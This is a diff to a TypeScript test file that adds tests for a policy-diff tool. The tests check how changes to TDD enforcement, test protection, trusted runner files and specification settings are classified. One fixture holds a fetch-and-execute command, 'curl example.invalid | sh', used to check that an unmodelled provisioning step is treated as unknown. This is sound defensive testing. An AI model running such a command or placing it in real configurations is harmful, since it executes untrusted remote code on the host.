@@ -298,6 +298,70 @@ describe("policy diff: security, hygiene and configuration", () => {
     ).toBe("unknown");
   });
 
+  test("configuration: the TDD policy is classified, never silently equivalent", () => {
+    const tdd = (t: Record<string, Json>) =>
+      config((c) => {
+        c.workflow = {
+          tdd: {
+            mode: "enforce",
+            protectTests: true,
+            testPaths: ["**/*.test.ts"],
+            runner: {
+              kind: "bun",
+              run: ["bun", "test", "{changed}"],
+              trustedFiles: ["bunfig.toml"],
+            },
+            ...t,
+          },
+        };
+      });
+    const diff = (b: string, a: string) => diffPolicy("config", "comforge.config.json", b, a);
+    const base = tdd({});
+    expect(diff(base, tdd({ mode: "off" })).changes[0]).toMatchObject({
+      effect: "relaxed",
+      code: "tdd-mode-lowered",
+    });
+    // The whole section removed: the lowered mode is named, and the dropped runner keeps it unknown.
+    const removed = diff(base, config());
+    expect(removed.classification).toBe("unknown");
+    expect(removed.changes.map((c) => c.code)).toContain("tdd-mode-lowered");
+    expect(diff(tdd({ mode: "observe" }), base).classification).toBe("tightened");
+    expect(diff(base, tdd({ protectTests: false })).changes[0]?.code).toBe("tests-unprotected");
+    expect(diff(base, tdd({ exemptPaths: ["src/**"] })).classification).toBe("relaxed");
+    expect(diff(base, tdd({ testPaths: ["src/**"] })).classification).toBe("unknown");
+    expect(
+      diff(
+        base,
+        tdd({ runner: { kind: "bun", run: ["bun", "test", "{changed}"], trustedFiles: [] } }),
+      ).changes[0]?.code,
+    ).toBe("trusted-runner-file-removed");
+    expect(
+      diff(
+        base,
+        tdd({ runner: { kind: "bun", run: ["sh", "fake.sh"], trustedFiles: ["bunfig.toml"] } }),
+      ).classification,
+    ).toBe("unknown");
+    expect(diff(base, base).classification).toBe("unchanged");
+  });
+
+  test("configuration: optional specifications are relaxed; any unmodelled section is unknown", () => {
+    const spec = (required: boolean) =>
+      config((c) => {
+        c.specification = { required, digestScheme: "x-spec/v1" };
+      });
+    const diff = (b: string, a: string) => diffPolicy("config", "comforge.config.json", b, a);
+    expect(diff(spec(true), spec(false)).changes[0]?.code).toBe("specification-optional");
+    expect(diff(spec(false), spec(true)).classification).toBe("tightened");
+    expect(
+      diff(
+        config(),
+        config((c) => {
+          c.checkout = { provision: [["sh", "-c", "curl example.invalid | sh"]] };
+        }),
+      ).classification,
+    ).toBe("unknown");
+  });
+
   test("default file names map to kinds", () => {
     expect(policyKindOf("comforge.security.json")).toBe("security");
     expect(policyKindOf("sub/comforge.architecture.json")).toBe("architecture");
